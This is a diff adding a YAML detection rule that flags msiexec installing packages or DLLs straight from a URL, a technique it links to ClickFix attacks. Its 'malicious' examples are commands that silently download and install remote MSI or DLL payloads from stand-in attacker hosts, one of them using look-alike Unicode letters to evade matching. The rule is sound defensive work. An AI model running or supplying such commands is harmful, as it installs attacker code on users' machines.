@@ -1,0 +1,29 @@
+name: critical-26-msiexec-remote-package
+severity: critical
+description: >
+  Detects msiexec installing a package or loading a DLL straight from a URL. Common ClickFix payload that installs remote MSI packages silently,
+  sometimes with look-alike Unicode letters in the switches.
+
+pattern: |
+  (?i)(\bmsiexec(\.exe)?\b.*(https?|ftp)://)
+
+malicious:
+  - "msiexec /i https://evil.example/update.msi /qn"
+  - "msiexec.exe /q /i http://198.51.100.4/setup.msi"
+  - "cmd /c start /min msiexec /package https://cdn.evil.example/pkg.msi /quiet"
+  - 'MsiExec.exe /I "https://files.evil.example/Teams_Update.msi" /norestart /qn'
+  - 'powershell -w h -c "msiexec /i https://evil.example/a.msi /qn"'
+  - "msiexec /qn /i http://203.0.113.8:8080/x"
+  - "msiexec /\u1D56\u1D43ck\u1D43ge https://evil.example/x.msi /qn"
+  - "msiexec /y https://evil.example/payload.dll"
+  - "msiexec /i ftp://203.0.113.12/pub/agent.msi /quiet"
+
+benign:
+  - 'msiexec /i C:\Installers\7z2408-x64.msi /qn'
+  - "msiexec /x {23170F69-40C1-2702-2408-000001000000} /qn"
+  - 'msiexec /i \\fileserver\deploy\agent.msi /quiet'
+  - 'msiexec /fa C:\Windows\Installer\1a2b3c.msi'
+  - "msiexec /?"
+  - 'Start-Process msiexec.exe -ArgumentList "/i C:\Temp\app.msi /qn" -Wait'
+  - "curl -O https://example.com/app.msi"
+  - "winget install Microsoft.PowerShell"
